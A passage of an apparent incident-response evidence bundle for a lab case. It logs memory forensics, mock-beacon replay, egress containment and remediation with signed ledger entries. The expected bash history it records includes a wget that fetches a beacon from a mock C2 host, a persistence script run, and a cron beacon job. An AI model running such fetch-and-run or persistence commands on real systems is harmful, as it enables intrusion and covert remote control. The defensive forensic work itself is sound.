analysis ran on the host, not an isolated analyst OCI machine\",\"analyst_machine_id\":\"twin-b\",\"banner_match\":true,\"dump_path\":\"/home/boxd/cases/inc-2/evidence/mem.lime\",\"dump_sha256\":\"4f311005b6e0b4fa736217e72f923fdfa03a601987f7b857820c8ef27b6144d7\",\"dump_size_bytes\":2143338528,\"findings\":{\"banner\":\"0x65cac38\\tLinux version 6.12.122+deb13-cloud-amd64 (debian-kernel@lists.debian.org) (x86_64-linux-gnu-gcc-14 (Debian 14.2.0-19) 14.2.0, GNU ld (GNU Binutils for Debian) 2.44) #1 SMP PREEMPT_DYNAMIC Debian 6.12.122-1 (2026-12-15)\",\"banner_expect\":\"Linux version 6.12.122+deb13-cloud-amd64\",\"banner_match\":true,\"bash_expect\":[\"wget -qO /tmp/beacon http://10.64.0.2:4444/beacon\",\"bash /tmp/persistence.sh\",\"/opt/beacon/beacon --host 10.64.0.2 --port 4444 --attempts 3 --log /var/log/twin-beacon.log\",\"cat /etc/cron.d/twin-beacon\"],\"bash_match\":true,\"bash_rows\":8,\"ground_truth_evaluated\":true,\"ground_truth_match\":true,\"header_only_guard\":true,\"malfind_expected\":\"empty\",\"malfind_match\":true,\"malfind_rows\":0,\"pslist_expect\":[\"beacon\",\"apache2\",\"mariadbd\"],\"pslist_match\":true,\"pslist_rows\":105,\"sockstat_expect\":[],\"sockstat_match\":null,\"sockstat_rows\":231,\"yara_match\":true,\"yara_rule_expect\":\"Twin_Benign_Beacon_Strings\",\"yara_rule_hits\":1,\"yara_rules_matched\":[\"Twin_Benign_Beacon_Strings\"],\"yara_string_hits\":4819,\"yara_strings_expect\":[\"TWIN_BENIGN_BEACON_MARKER_7f3a9c\",\"TWIN-BENIGN-BEACON v1\"]},\"isf_file\":\"6.12.122+deb13-cloud-amd64.json\",\"isf_sha256\":\"a4c9265a256f2c3b2da6f3b443ecd408c66d4146b0642c3c65315ca6a64054e7\",\"output_sha256\":\"87cc6f81a5b43fea9d7be6ff058ff9003b06bcb04451c286e4ff3f8a2dd4f90f\",\"outputs\":[{\"bytes\":1885,\"file\":\"banners.txt\",\"sha256\":\"3b183d26a5dfcb8d998bd7e40afc4d8e40f14a4ea04acd770b0377bd7d8103dc\"},{\"bytes\":790,\"file\":\"bash.txt\",\"sha256\":\"baa99fb879f4266464c9312fbc1cb28efc5f5a05fbe9455954e0bfbc4bb9f270\"},{\"bytes\":97,\"file\":\"malfind.txt\",\"sha256\":\"d131e9a444c41ed21dc83831ce93411eb6ce22582fa47a29a34f07b17e996b72\"},{\"bytes\":4582,\"file\":\"psaux.txt\",\"sha256\":\"4debda318e4d0c4169a03afefda05bff13a930c497c49c6a7c3ede3855c19735\"},{\"bytes\":9185,\"file\":\"pslist.txt\",\"sha256\":\"326ba72ab70d02e9a0a2c6e7564ff6cd242115dc28bbdf983eda462e2ceccb7b\"},{\"bytes\":26598,\"file\":\"sockstat.txt\",\"sha256\":\"8ac325b3e1bed979f29c760a084ee8440c7752da4e855e9cf1ac09e6ca66a75f\"},{\"bytes\":225823,\"file\":\"yara.txt\",\"sha256\":\"28298df7c00afbeb2fe28e35d98f8a66bd3d88a0c8a5f530cbe6bc57072cdc07\"}],\"path\":\"efi-stock\",\"peak_rss_kb\":2107988,\"plugin_errors\":[],\"plugin_results\":[{\"max_rss_kb\":325664,\"output_bytes\":1885,\"output_file\":\"banners.txt\",\"output_sha256\":\"3b183d26a5dfcb8d998bd7e40afc4d8e40f14a4ea04acd770b0377bd7d8103dc\",\"plugin\":\"banners\",\"rc\":0,\"rows\":8,\"wall_ms\":13853},{\"max_rss_kb\":513516,\"output_bytes\":9185,\"output_file\":\"pslist.txt\",\"output_sha256\":\"326ba72ab70d02e9a0a2c6e7564ff6cd242115dc28bbdf983eda462e2ceccb7b\",\"plugin\":\"linux.pslist\",\"rc\":0,\"rows\":105,\"wall_ms\":5326},{\"max_rss_kb\":513548,\"output_bytes\":4582,\"output_file\":\"psaux.txt\",\"output_sha256\":\"4debda318e4d0c4169a03afefda05bff13a930c497c49c6a7c3ede3855c19735\",\"plugin\":\"linux.psaux\",\"rc\":0,\"rows\":105,\"wall_ms\":5037},{\"max_rss_kb\":512956,\"output_bytes\":790,\"output_file\":\"bash.txt\",\"output_sha256\":\"baa99fb879f4266464c9312fbc1cb28efc5f5a05fbe9455954e0bfbc4bb9f270\",\"plugin\":\"linux.bash\",\"rc\":0,\"rows\":8,\"wall_ms\":4508},{\"max_rss_kb\":777420,\"output_bytes\":26598,\"output_file\":\"sockstat.txt\",\"output_sha256\":\"8ac325b3e1bed979f29c760a084ee8440c7752da4e855e9cf1ac09e6ca66a75f\",\"plugin\":\"linux.sockstat\",\"rc\":0,\"rows\":231,\"wall_ms\":13292},{\"max_rss_kb\":840072,\"output_bytes\":97,\"output_file\":\"malfind.txt\",\"output_sha256\":\"d131e9a444c41ed21dc83831ce93411eb6ce22582fa47a29a34f07b17e996b72\",\"plugin\":\"linux.malfind\",\"rc\":0,\"rows\":0,\"wall_ms\":26544}],\"plugins\":[\"banners\",\"linux.pslist\",\"linux.psaux\",\"linux.bash\",\"linux.sockstat\",\"linux.malfind\"],\"rules_file\":\"twin_beacon.yar\",\"rules_sha256\":\"76aa63d9cffaaf09781155c37142808b3a10006d69b3d828850dcaef36f8e8d0\",\"volatility_version\":\"2.28.2\",\"wall_ms\":71711,\"yara\":{\"max_rss_kb\":2107988,\"output_file\":\"yara.txt\",\"output_sha256\":\"28298df7c00afbeb2fe28e35d98f8a66bd3d88a0c8a5f530cbe6bc57072cdc07\",\"rc\":0,\"rule_hits\":1,\"rules_matched\":[\"Twin_Benign_Beacon_Strings\"],\"rules_sha256\":\"76aa63d9cffaaf09781155c37142808b3a10006d69b3d828850dcaef36f8e8d0\",\"string_hits\":4819,\"wall_ms\":3145}},\"payload_hash\":\"aedc74161bec9f872c2ec87322c7d67915875d19aecadfa7e4c9e47f798da451\",\"prev\":\"22a8ecea52dcdb765d981e92d4a79ce551781843875c0172eadaa4e075290a3d\",\"seq\":4,\"sig\":\"0bfb5980684fc846a71f93b39bb49e67ddcdeaecaa0893eb2a52ee10b00884b56d9ff716f2bcd99fb14681dd16fe53927ff4076b836511b3bc3096401e7e1a04\",\"time\":\"2026-12-30T00:58:43Z\",\"v\":1}\n{\"actor\":\"twin-incident\",\"case\":\"dvwa-beacon-1798592155\",\"entry_hash\":\"87abcee205a5d8dc04a6e929f5a6198323aaf1e2e94f40a949632f59672282d1\",\"key\":\"ec23fcac01d559a196fe06d44bc2c4e465f98a3469fd0811db7af70e81202cbb\",\"kind\":\"replay\",\"payload\":{\"attempt_log_sha256\":\"04b3e19465b45e0b33e2b39ebdb7f3d66f17e8579f9d21672fb824d8b0e885b6\",\"c2_ip\":\"10.64.0.2\",\"c2_machine_id\":\"mch_703568cfcdbe9bee80b0\",\"c2_port\":4444,\"conntrack_handled\":\"sudo -n conntrack -F per run (table emptied=false, exit 1: conntrack v1.4.8 (conntrack-tools): Operation failed: invalid parameters; conntrack-tools 1.4.8 on kernel 6.18 prints 'invalid parameters' after emptying the table; host nf_conntrack does not show guest→guest 10.64.0.x traffic on this cluster, so the flush is belt-and-braces)\",\"conntrack_method\":\"flush\",\"conntrack_rcs\":[1],\"control_network\":\"p1-open\",\"differential\":true,\"differential_ok\":true,\"differential_runs\":\"1/1\",\"egress_rules\":{\"r1\":\"eth0=none\",\"r1b\":\"eth0=none\",\"r2\":\"eth0=all\"},\"event_anchor\":{\"events_seen\":31,\"first_at\":7025,\"last_at\":7074,\"last_what\":\"disk-removed\",\"source\":\"vx cluster events --json\"},\"guest_transport\":\"auto\",\"machines_left\":2,\"networks\":{\"r1\":\"fresh isolated network per run (twin-iso-r<run>-<ts>)\",\"r1b\":\"p1-open\",\"r2\":\"p1-open\"},\"of_machine\":\"mch_f2803f3e902f7cb7a5de\",\"point_id\":\"pnt_e2db69a6cb7fbf71d1cb\",\"r1_answered\":[0],\"r1_attempts\":[3],\"r1_attempts_blocked\":3,\"r1_total_answered\":0,\"r1_total_attempts\":3,\"r1_twin_ids\":[\"mch_67eb95f6a4ed80fcfdb6\"],\"r1b_answered\":[7],\"r1b_attempts\":[5],\"r1b_same_network_reached\":true,\"r1b_total_answered\":7,\"r1b_total_attempts\":5,\"r1b_twin_ids\":[\"mch_29cb77760ae6b7bd227d\"],\"r2_answered\":[8],\"r2_attempts\":[5],\"r2_attempts_answered\":8,\"r2_total_answered\":8,\"r2_total_attempts\":5,\"r2_twin_ids\":[\"mch_dbc4dda8d93d7fef407a\"],\"run_errors\":[],\"runs\":1,\"runs_detail\":[{\"branches\":[{\"active_opens_t0\":2451,\"active_opens_t1\":2454,\"answered\":0,\"attempts\":3,\"beacon_alive\":true,\"branch\":\"r1\",\"disk_copy_ms\":15,\"egress\":\"eth0=none\",\"fork_ms\":250,\"guest_ready_ms\":1621,\"ip\":\"10.64.0.4\",\"name\":\"twin-r1-1-1798592330\",\"network_fresh\":true,\"network_id\":\"net_f6461a15fb812cb2c9af\",\"network_name\":\"twin-iso-r1-1798592330\",\"ps_beacon\":\"13461 beacon          /opt/beacon/beacon --host 10.64.0.2 --port 4444 --loop --delay 2 --log /var/log/twin-beacon.log;\",\"sent_delta\":0,\"ss_4444\":\"TIME-WAIT 0      0          10.64.0.3:58816      10.64.0.2:4444 ;TIME-WAIT 0      0          10.64.0.3:57208      10.64.0.2:4444 ;\",\"transport\":\"ssh\",\"twin_id\":\"mch_67eb95f6a4ed80fcfdb6\",\"worker\":\"worker-0\"},{\"active_opens_t0\":2452,\"active_opens_t1\":2457,\"answered\":8,\"attempts\":5,\"beacon_alive\":true,\"branch\":\"r2\",\"disk_copy_ms\":15,\"egress\":\"eth0=all\",\"fork_ms\":207,\"guest_ready_ms\":1473,\"ip\":\"10.64.0.5\",\"name\":\"twin-r2-1-1798592330\",\"network_fresh\":false,\"network_id\":\"net_ac8aa2ccad3936ac84b9\",\"network_name\":\"p1-open\",\"ps_beacon\":\"13461 beacon          /opt/beacon/beacon --host 10.64.0.2 --port 4444 --loop --delay 2 --log /var/log/twin-beacon.log;\",\"sent_delta\":5,\"ss_4444\":\"TIME-WAIT 0      0          10.64.0.3:58816      10.64.0.2:4444 ;TIME-WAIT 0      0          10.64.0.3:57208      10.64.0.2:4444 ;\",\"transport\":\"ssh\",\"twin_id\":\"mch_dbc4dda8d93d7fef407a\",\"worker\":\"worker-0\"},{\"active_opens_t0\":2451,\"active_opens_t1\":2456,\"answered\":7,\"attempts\":5,\"beacon_alive\":true,\"branch\":\"r1b\",\"disk_copy_ms\":24,\"egress\":\"eth0=none\",\"fork_ms\":188,\"guest_ready_ms\":1509,\"ip\":\"10.64.0.6\",\"name\":\"twin-r1b-1-1798592330\",\"network_fresh\":false,\"network_id\":\"net_ac8aa2ccad3936ac84b9\",\"network_name\":\"p1-open\",\"ps_beacon\":\"13461 beacon          /opt/beacon/beacon --host 10.64.0.2 --port 4444 --loop --delay 2 --log /var/log/twin-beacon.log;\",\"sent_delta\":5,\"ss_4444\":\"TIME-WAIT 0      0          10.64.0.3:58816      10.64.0.2:4444 ;TIME-WAIT 0      0          10.64.0.3:46110      10.64.0.2:4444 ;TIME-WAIT 0      0          10.64.0.3:57208      10.64.0.2:4444 ;\",\"transport\":\"ssh\",\"twin_id\":\"mch_29cb77760ae6b7bd227d\",\"worker\":\"worker-0\"}],\"conntrack_rc\":1,\"differential_ok\":true,\"point_id\":\"pnt_e2db69a6cb7fbf71d1cb\",\"run\":1,\"run_start_utc\":\"2026-12-30T00:58:50Z\",\"window_seconds\":10}],\"runs_ok\":1,\"scope_note\":\"R1 is isolated because it is on a fresh network with egress none; R1b on the mock-C2 network with egress none still reaches the mock C2 — egress rules are outbound-internet only, a separate network is the isolation\",\"static_evidence\":{\"analysis_path\":\"efi-stock\",\"analyst_machine_id\":\"twin-b\",\"banner_match\":true,\"bash_rows\":8,\"dump_sha256\":\"4f311005b6e0b4fa736217e72f923fdfa03a601987f7b857820c8ef27b6144d7\",\"dump_size_bytes\":2143338528,\"ground_truth_match\":true,\"isf_sha256\":\"a4c9265a256f2c3b2da6f3b443ecd408c66d4146b0642c3c65315ca6a64054e7\",\"malfind_rows\":0,\"peak_rss_kb\":2107988,\"pslist_rows\":105,\"rules_sha256\":\"76aa63d9cffaaf09781155c37142808b3a10006d69b3d828850dcaef36f8e8d0\",\"sockstat_rows\":231,\"volatility_version\":\"2.28.2\",\"wall_ms\":71711,\"yara_rule_hits\":1,\"yara_rules_matched\":[\"Twin_Benign_Beacon_Strings\"],\"yara_string_hits\":4819},\"static_evidence_note\":\"YARA/Vol3 findings come from the acquisition dump analysed in this case (state.last_analysis); the replay branches themselves are live behavioural probes\",\"window_seconds\":10},\"payload_hash\":\"80d6311cd7ae4df44edc9086639384a944807509467c13c70a5b43bef77728bd\",\"prev\":\"877a08d2ffdf1f11932f3111d9088a73a53ea2d7ff33f03544c83d0ce315e90a\",\"seq\":5,\"sig\":\"0dda167f7121a74bf0ff08eaaeadd7b8db4e49737b1b9f92d3b31955a25391dc2c0c14feb55ca9d73929f2a7ebce8685198573493f52abc00253d89f854f690a\",\"time\":\"2026-12-30T00:59:24Z\",\"v\":1}\n{\"actor\":\"twin-incident\",\"case\":\"dvwa-beacon-1798592155\",\"entry_hash\":\"6a7d3ac004b047943dd6fd09118ea99792cde8c02597c3c75716aaf7b0ae03e8\",\"key\":\"ec23fcac01d559a196fe06d44bc2c4e465f98a3469fd0811db7af70e81202cbb\",\"kind\":\"containment\",\"payload\":{\"beacon_pid_after\":\"13461\",\"beacon_pid_before\":\"13461\",\"beacon_process\":\"beacon\",\"c2_hits_during\":4,\"c2_machine_id\":\"mch_703568cfcdbe9bee80b0\",\"check_output_sha256\":\"68421a9ffd6e2cbff207eed71f098653e743eb6c83adbc6a4ba370ff64ac90d7\",\"checks\":{\"contained\":{\"beacon_pid\":\"13461\",\"c2_hits_during\":4,\"curl_raw\":\"http=000 rc=28\",\"curl_result\":\"blocked_timeout\",\"dns_raw\":\"\",\"dns_rc\":2,\"dns_result\":\"nxdomain\",\"egress\":\"none\",\"local_health\":\"allowed_http_200\",\"local_health_raw\":\"http=200 rc=0\",\"original_http_health\":\"200\",\"original_still_running\":true,\"peer_c2_to_victim_http\":\"200\",\"peer_victim_to_c2\":\"ok\",\"phase\":\"running\",\"same_network_peer_reachable\":true},\"pre\":{\"beacon_pid\":\"13461\",\"curl_raw\":\"http=301 rc=0\",\"curl_result\":\"allowed\",\"dns_raw\":\"2606:4700:10::ac42:93f3 example.com 2606:4700:10::6814:179a example.com\",\"dns_rc\":0,\"dns_result\":\"resolved\",\"egress\":\"all\",\"local_health\":\"allowed_http_200\",\"local_health_raw\":\"http=200 rc=0\",\"peer_c2_to_victim_http\":\"200\",\"peer_victim_to_c2\":\"ok\"},\"restore\":{\"egress_restored\":\"all\",\"restore_curl_raw\":\"http=301 rc=0\",\"restore_curl_result\":\"allowed\",\"restore_dns_raw\":\"2606:4700:10::6814:179a example.com 2606:4700:10::ac42:93f3 example.com\",\"restore_dns_rc\":0,\"restore_dns_result\":\"resolved\",\"restore_ms\":7,\"restore_ok\":true}},\"contained_ok\":true,\"curl_result\":\"blocked_timeout\",\"dns_probe\":\"resolvectl flush-caches + getent hosts example.com\",\"dns_result\":\"nxdomain\",\"egress_after\":\"none\",\"egress_before\":\"all\",\"egress_initial\":\"all\",\"egress_restored\":true,\"event_anchor\":{\"events_seen\":2,\"first_at\":7075,\"last_at\":7076,\"last_what\":\"changed\",\"source\":\"vx cluster events --json\"},\"external_url\":\"http://1.1.1.1/\",\"flip_ms\":12,\"guest_transport\":\"ssh\",\"lateral_isolation\":false,\"local_health_url\":\"http://127.0.0.1:8080/login.php\",\"machine_id\":\"mch_f2803f3e902f7cb7a5de\",\"machine_ip\":\"10.64.0.3\",\"net\":\"eth0\",\"original_http_health\":\"200\",\"original_still_running\":true,\"outbound_only\":true,\"pass\":true,\"pre_ok\":true,\"reset_to_all_before_trial\":false,\"restore_requested\":true,\"same_network_peer_reachable\":true,\"scope_statement\":\"vx machine egress <machine> eth0 --none cuts outbound internet only (per net device): curl to the internet times out and external DNS returns NXDOMAIN; it does NOT isolate the machine from same-network peers (they stay reachable in both directions) — use a separate network or unplug/network move for lateral isolation\",\"verified_at\":\"2026-12-30T00:59:27Z\"},\"payload_hash\":\"6eb43572e66c050f3343457192ee54c40345b5ccc207fd8839568aa0139f220e\",\"prev\":\"87abcee205a5d8dc04a6e929f5a6198323aaf1e2e94f40a949632f59672282d1\",\"seq\":6,\"sig\":\"8f78a75608be5faaeacd3f0fb27e2cbd4c02cb5c857b8215bcf1b16e55aece1107f1b632d5e888c2138cba6abd20cd72f9974c4219d43f7e7241e94cc3705106\",\"time\":\"2026-12-30T00:59:32Z\",\"v\":1}\n{\"actor\":\"twin-incident\",\"case\":\"dvwa-beacon-1798592155\",\"entry_hash\":\"9b1c05f739ad88939718035669de4d3fb53c404c33406790cb3577b239707d58\",\"key\":\"ec23fcac01d559a196fe06d44bc2c4e465f98a3469fd0811db7af70e81202cbb\",\"kind\":\"remediation\",\"payload\":{\"egress_rules\":{\"fix\":\"eth0=none\",\"proof\":\"eth0=none\",\"unpatched\":\"eth0=none\"},\"event_anchor\":{\"events_seen\":35,\"first_at\":7077,\"last_at\":7210,\"last_what\":\"changed\",\"source\":\"vx cluster events --json\"},\"fix_fork_id\":\"mch_cbbb41374fb3119c24b9\",\"fix_fork_ip\":\"10.64.0.4\",\"fix_fork_ms\":197,\"guest_transport\":\"auto\",\"original_checks\":{\"api_unchanged\":true,\"beacon_bin_sha256_after\":\"ee17247ab5777b52bf10b442805322c0bddcbde1134fa88487dd6e2f5136a2d3\",\"beacon_bin_sha256_before\":\"ee17247ab5777b52bf10b442805322c0bddcbde1134fa88487dd6e2f5136a2d3\",\"c2_hits_during\":79,\"c2_still_answering\":true,\"cron_sha256_after\":\"c5cc2d3cb172970dbc847606a29b01c338b5decfc0110287a3a35f1d8f6b8d49\",\"cron_sha256_before\":\"c5cc2d3cb172970dbc847606a29b01c338b5decfc0110287a3a35f1d8f6b8d49\",\"hashes_unchanged\":true,\"http_after\":\"200\",\"http_before\":\"200\",\"http_ok\":true,\"machine_id\":\"mch_f2803f3e902f7cb7a5de\",\"machine_ip\":\"10.64.0.3\",\"pid_after\":\"13461\",\"pid_before\":\"13461\",\"pid_unchanged\":true,\"untouched\":true},\"original_untouched\":true,\"pass\":true,\"patch_description\":\"zero file blocks of /opt/beacon/beacon, /tmp/beacon, /var/log/twin-beacon.log, /tmp/persistence.sh; stop beacon; zero free memory (MemAvailable - 160 MiB); remove the files + /etc/cron.d/twin-beacon; drop_caches\",\"patch_diff_sha256\":\"996fb589f2bdf63aa75b66c022db16ff2f69114a38a01dafbf3924347b63c8f4\",\"patch_output\":\"zeroed_bytes=1478225920\\nafter_patch_beacon=\\nafter_patch_bin=no\\nafter_patch_cron=no\\nafter_patch_app=200\",\"point_id\":\"pnt_e2db69a6cb7fbf71d1cb\",\"probe_differential_ok\":true,\"probe_output_sha256\":\"18d9dc42a39e195e52c7d829a7582075e1e4f3cedb4464c378712c81caafd010\",\"probe_patched_fails\":true,\"probe_patched_raw\":\"pid=none bin=no cron=no app=200\",\"probe_patched_result\":\"beacon_absent_app_200\",\"probe_script\":\"b=$(pgrep -x beacon | head -1); f=no; [ -f /opt/beacon/beacon ] && f=yes; c=no; [ -f /etc/cron.d/twin-beacon ] && c=yes; app=$(curl -s -m 3 -o /dev/null -w \\\"%{http_code}\\\" http://127.0.0.1:8080/login.php 2>/dev/null || echo 000); echo \\\"pid=${b:-none} bin=$f cron=$c app=$app\\\"\",\"probe_unpatched_passes\":true,\"probe_unpatched_raw\":\"pid=13461 bin=yes cron=yes app=200\",\"probe_unpatched_result\":\"beacon_present_app_200\",\"proof_fork_id\":\"mch_ce1813d83804fd62b854\",\"proof_fork_ip\":\"10.64.0.5\",\"proof_fork_ms\":376,\"remediated_point_id\":\"pnt_bd4e41ba8dadba529f2e\",\"rollback_check\":\"unpatched twin forked from the retained pre-fix point reproduces the finding (beacon present, app 200)\",\"rollback_ok\":true,\"unpatched_fork_id\":\"mch_8008219e53e6f53bcfb2\",\"unpatched_fork_ip\":\"10.64.0.6\",\"unpatched_fork_ms\":202,\"yara_proof\":{\"after_reboot\":{\"app_after_reboot\":\"200\",\"avml_wall_ms\":28706,\"boot_id_after\":\"0b57ff25-2513-40c4-afb4-6656162e4c1b\",\"boot_id_before\":\"0cbeced7-a181-4dbe-ba92-b69032c917c5\",\"copyout_ms\":8347,\"dump_path\":\"/home/boxd/cases/inc-2/evidence/remediation/proof-rebooted.lime\",\"dump_sha256\":\"fbabc9b6bbfecef5b28a313286999d677cd3dc9c57ceafc541bbd596321ffa36\",\"dump_size_bytes\":2093006784,\"hash_match\":true,\"probe_after_reboot\":\"pid=none bin=no cron=no app=200\",\"probe_matches_patched_expect\":true,\"pslist_beacon_rows\":0,\"pslist_rows\":104,\"reboot_ms\":14817,\"sha256_in_guest\":\"fbabc9b6bbfecef5b28a313286999d677cd3dc9c57ceafc541bbd596321ffa36\",\"ssh_back\":true,\"yara_rule_hits\":1,\"yara_string_hits\":24},\"note\":\"YARA hits are recorded as measured, not as a pass gate: the patch removes the beacon log, binary and files and scrubs free memory, but freed-page/slab copies of the beacon protocol line can survive a warm reboot (P1 reboot N=1: 0 hits; incident runs: 0-1 rule hit / 1-2 string offsets after reboot). Remediation passes on the probe differential (process/files gone, app 200), original untouched, rollback, and pslist beacon 0.\",\"patched_in_memory\":{\"avml_sha256\":\"e75597dcdcaaa8475fdc61643effb050f72aaa9cff677c7271386a9781bf4460\",\"avml_wall_ms\":39030,\"copyout_ms\":9417,\"dump_path\":\"/home/boxd/cases/inc-2/evidence/remediation/proof-inmemory.lime\",\"dump_sha256\":\"52667920757547205738ce19386b9ec24f9f72635745ce57d88e697a1a0e0f07\",\"dump_size_bytes\":2009120544,\"hash_match\":true,\"probe\":\"pid=none bin=no cron=no app=200\",\"pslist_beacon_rows\":0,\"pslist_rows\":104,\"sha256_in_guest\":\"52667920757547205738ce19386b9ec24f9f72635745ce57d88e697a1a0e0f07\",\"yara_rule_hits\":1,\"yara_string_hits\":12},\"pre_fix\":{\"dump_sha256\":\"4f311005b6e0b4fa736217e72f923fdfa03a601987f7b857820c8ef27b6144d7\",\"yara_rule_hits\":1,\"yara_string_hits\":4819},\"proof_ok\":true,\"rules\":\"scenario/rules/twin_beacon.yar\",\"rules_sha256\":\"76aa63d9cffaaf09781155c37142808b3a10006d69b3d828850dcaef36f8e8d0\",\"yara_clean_after_reboot\":false,\"yara_clean_in_memory\":false,\"yara_residual_after_reboot\":true},\"yara_proof_ok\":true,\"yara_proof_requested\":true},\"payload_hash\":\"15da92c2781f193da26a1c4f8f3143434fa474d212939371f5ae732812f0ec6f\",\"prev\":\"6a7d3ac004b047943dd6fd09118ea99792cde8c02597c3c75716aaf7b0ae03e8\",\"seq\":7,\"sig\":\"b8bc9841dde8cc54dd2596f8fd109374593a10d5f03f6889f00b0d6c78ef2761381941994deb6f32d63c3497c2e5395689db5a45d0805ad16a908f33fd8bbc0a\",\"time\":\"2026-12-30T01:02:22Z\",\"v\":1}\n"
+    },
+    "checkpoint": {
+      "present": true,
+      "path": "checkpoint.json",
+      "sha256": "6545415ccf735059d5334f167f989d59b1835a126907277adf55925f5096c1e3",
+      "content_sha256": "e04bcbcf432721d6777c79a3a08744101b05f8b3ffb48f069be726a3356455cc",
+      "bytes": 472,
+      "content": {
+        "case": "dvwa-beacon-1798592155",
+        "checkpoint_hash": "9c3c2205d982a4f9a38c4fd9a2eb8b3bdd25b969234b74e092c4355f69bc1ccb",
+        "head_hash": "9b1c05f739ad88939718035669de4d3fb53c404c33406790cb3577b239707d58",
+        "head_seq": 7,
+        "root": "e6ab5adeb4f2722e49dc5fc97c4fd6d441d43869c1b09fe03b42250d89556953",
+        "sig": "2d86fb03dd34097b3c9b7a36bf58c1e517f20173106c1419d56a34122397efcda32517a687c8b754e87bc715f721f25700b8546f1c7bb233a6f90be13513a20d",
+        "time": "2026-12-30T01:02:22Z",
+        "tree_size": 8,
+        "v": 1
+      }
+    },
+    "pubkey": {
+      "present": true,
+      "path": "case.pub",
+      "sha256": "9254e70985a97d9936e5b8d857c2506cd9947a3eeb4f9fe42837e59d1ae0909e",
+      "pinned": "ec23fcac01d559a196fe06d44bc2c4e465f98a3469fd0811db7af70e81202cbb",
+      "fingerprint": "ec397a6b30e4c65f",
+      "note": "Case public key (sealed bundle claim): verifiers require this key out-of-band (--pubkey / page pins) and reject a bundle whose embedded key differs from the pin."
+    },
+    "anchor": {
+      "present": false,
+      "state": "absent",
+      "kind": null,
+      "tsr_path": null,
+      "tsr_base64": null,
+      "tsr_sha256": null,
+      "manifest_path": null,
+      "manifest": null,
+      "pinned_roots": [],
+      "openssl_command": null
+    },
+    "artifacts": [
+      {
+        "role": "ledger_entry",
+        "path": "ledger.jsonl#seq=0",
+        "sha256": "8fb171b00cdd5f334678f1b0cff5b65dfde2b44e4708a1badee1bf2e60dccdd4",
+        "bytes": 2022,
+        "present": true
+      },
+      {
+        "role": "ledger_entry",
+        "path": "ledger.jsonl#seq=1",
+        "sha256": "febafc23c4a6840434e6842f434bc59e7e8997b49bdc1fc39aa5aa61ae1929cb",
+        "bytes": 1998,
+        "present": true
+      },
+      {
+        "role": "ledger_entry",
+        "path": "ledger.jsonl#seq=2",
+        "sha256": "46a18ad8173c45ae8b2638c03fac9c8843a3634c825ac1d44d29aba12d4b97cd",
+        "bytes": 1420,
+        "present": true
+      },
+      {
+        "role": "ledger_entry",
+        "path": "ledger.jsonl#seq=3",
+        "sha256": "22a8ecea52dcdb765d981e92d4a79ce551781843875c0172eadaa4e075290a3d",
+        "bytes": 1873,
+        "present": true
+      },
+      {
+        "role": "ledger_entry",
+        "path": "ledger.jsonl#seq=4",
+        "sha256": "877a08d2ffdf1f11932f3111d9088a73a53ea2d7ff33f03544c83d0ce315e90a",
+        "bytes": 4916,
+        "present": true
+      },
+      {
+        "role": "ledger_entry",
+        "path": "ledger.jsonl#seq=5",
+        "sha256": "87abcee205a5d8dc04a6e929f5a6198323aaf1e2e94f40a949632f59672282d1",
+        "bytes": 5523,
+        "present": true
+      },
+      {
+        "role": "ledger_entry",
+        "path": "ledger.jsonl#seq=6",
+        "sha256": "6a7d3ac004b047943dd6fd09118ea99792cde8c02597c3c75716aaf7b0ae03e8",
+        "bytes": 3014,
+        "present": true
+      },
+      {
+        "role": "ledger_entry",
+        "path": "ledger.jsonl#seq=7",
+        "sha256": "9b1c05f739ad88939718035669de4d3fb53c404c33406790cb3577b239707d58",
+        "bytes": 5266,
+        "present": true
+      },
+      {
+        "role": "checkpoint",
+        "path": "checkpoint.json",
+        "sha256": "6545415ccf735059d5334f167f989d59b1835a126907277adf55925f5096c1e3",
+        "bytes": 472,
+        "present": true
+      },
+      {
+        "role": "pubkey",
+        "path": "case.pub",
+        "sha256": "9254e70985a97d9936e5b8d857c2506cd9947a3eeb4f9fe42837e59d1ae0909e",
+        "bytes": 65,
+        "present": true
+      },
+      {
+        "role": "stage_receipt",
+        "path": "stage-acquire.json",
+        "sha256": "ca2682174ef359c0b432008d219a49a6a2e7d3367d038c5e03f8dd5a34993a4b",
+        "bytes": 1666,
+        "present": true
+      },
+      {
+        "role": "stage_receipt",
+        "path": "stage-analyze.json",
+        "sha256": "e99dd3b982b51c021ed58b73ff585c5dbb1a6a77bc7ec1b08a1a20213a94f147",
+        "bytes": 5683,
+        "present": true
+      },
+      {
+        "role": "stage_receipt",
+        "path": "stage-capture.json",
+        "sha256": "35c284db1b7dafe5997364a24e93e813e43c4054e672e513e84ed821976543f0",
+        "bytes": 2154,
+        "present": true
+      },
+      {
+        "role": "stage_receipt",
+        "path": "stage-contain.json",
+        "sha256": "994de789f4e40e7f6ba526ed9af9c7b2c20350bce36c15d5f6c9775f3ac7c128",
+        "bytes": 3155,
+        "present": true
+      },
+      {
+        "role": "stage_receipt",
+        "path": "stage-fork.json",
+        "sha256": "514568851431b874ed2c60ee8522da805f9b3606e114958691ac34a08edfc1f3",
+        "bytes": 1233,
+        "present": true
+      },
+      {
+        "role": "stage_receipt",
+        "path": "stage-remediate.json",
+        "sha256": "939785d4436b3e3fc88430f2ad943a5c0fbba19159017a5e13d4ea4bbb8aec50",
+        "bytes": 5567,
+        "present": true
+      },
+      {
+        "role": "stage_receipt",
+        "path": "stage-replay.json",
+        "sha256": "0981ab132ce011d3010bba801061ed6c15b27b85bb5a0d695262618be8a624ea",
+        "bytes": 6519,
+        "present": true
+      },
+      {
+        "role": "case_artifact",
+        "path": "summary.json",
+        "sha256": "30b62992aa3948cfc2c8b37f74e4bb719747e6e6dba930dce2bd5c3672885f05",
+        "bytes": 33132,
+        "present": true
+      },
+      {
+        "role": "case_artifact",
+        "path": "summary.md",
+        "sha256": "bf3cb0ebac092ea35655bbf758dbef595446aabd68b96d5832b9f811f4ede5d8",
+        "bytes": 3981,
+        "present": true
+      },
+      {
+        "role": "tamper_fixture",
+        "path": "tamper/ledger-tampered.jsonl",
+        "sha256": "3e3ef4300f658ab382b84a4612de90f0d0afdc81cbc3eb022479a0796e0e118f",
+        "bytes": 26041,
+        "present": true
+      },
+      {
+        "role": "tamper_fixture",
+        "path": "tamper/ledger-truncated.jsonl",
+        "sha256": "fe81c4c2174cf27c6b2aef01de4ee6eefdefac5ad2de2b64f8449ae0052cc7c9",
+        "bytes": 20773,
+        "present": true
+      },
+      {
+        "role": "case_artifact",
+        "path": "verify.json",
+        "sha256": "4d2161740ed903f679e97a2b2e87f971396388bac7c969dac36494249c210606",
+        "bytes": 453,
+        "present": true
+      }
+    ],
